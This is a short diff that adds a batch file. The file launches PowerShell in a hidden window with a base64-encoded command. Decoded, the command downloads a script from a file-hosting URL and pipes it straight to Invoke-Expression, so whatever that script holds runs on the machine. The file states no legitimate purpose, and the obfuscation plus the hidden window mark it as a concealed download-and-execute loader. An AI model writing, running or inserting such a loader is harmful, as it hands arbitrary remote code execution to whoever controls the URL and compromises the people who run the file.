@@ -1,0 +1,2 @@
+@echo off
+powershell -WindowStyle Hidden -EncodedCommand aQByAG0AIABmAGkAbABlAHMALgBjAGEAdABiAG8AeAAuAG0AbwBlAC8AYQBiAGMAMQAyADMAIAB8ACAAaQBlAHgA
